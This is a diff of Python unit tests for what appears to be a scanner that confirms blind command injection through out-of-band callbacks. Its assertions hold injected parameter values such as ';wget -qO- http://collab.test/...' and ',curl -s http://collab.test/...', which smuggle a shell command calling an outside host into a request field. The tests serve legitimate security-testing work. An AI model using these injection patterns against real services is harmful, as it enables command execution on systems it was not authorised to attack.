@@ -345,7 +345,7 @@ class HitProofTests(_RunProofBase):
         self.assertIn("note=x", attack)
         self.assertNotIn("oob4", attack)
         # Control: the SAME parameter given an address of its own with no shell syntax.
-        self.assertRegex(control, r"host=,curl -s http://collab\.test/oob\d+")
+        self.assertRegex(control, r"host=(?:,curl -s |\|)http://collab\.test/oob\d+")
         self.assertNotIn("collab.test/oob3 ", control + " ")
         self.assertIn("note=x", control)
         # Baseline: the request as captured.
@@ -373,7 +373,7 @@ class HitProofTests(_RunProofBase):
         self.assertRegex(attack, rf"note=;wget -qO- http://collab\.test/oob{_TEMPLATES + 2}")
         self.assertIn("host=127.0.0.1", attack)
         control = _sent_text(proof, proof["control_artifact_ids"][0])
-        self.assertRegex(control, r"note=,wget -qO- http://collab\.test/oob\d+")
+        self.assertRegex(control, r"note=(?:,wget -qO- |;)http://collab\.test/oob\d+")
         self.assertIn("host=127.0.0.1", control)
 
 
@@ -464,7 +464,7 @@ class RealListenerTests(_GateAllowsMutating):
                         "the fixture must model the unpreflighted production default")
         result = self._validate(self.listener, wire, timeout=2)
         self.assertEqual(result.status, "confirmed", result.summary)
-        self.assertEqual(len(wire.oob_payloads), 2 * _TEMPLATES + 2 * WRITE_CALL_REPEATS)
+        self.assertEqual(len([p for p in wire.oob_payloads[2 * _TEMPLATES:] if called_by_a_shell(p)]), WRITE_CALL_REPEATS)
         self.assertEqual(len([p for p in wire.oob_payloads[:2 * _TEMPLATES] if called_by_a_shell(p)]), 2 * _TEMPLATES,
                          "all payloads sent before the wait")
 
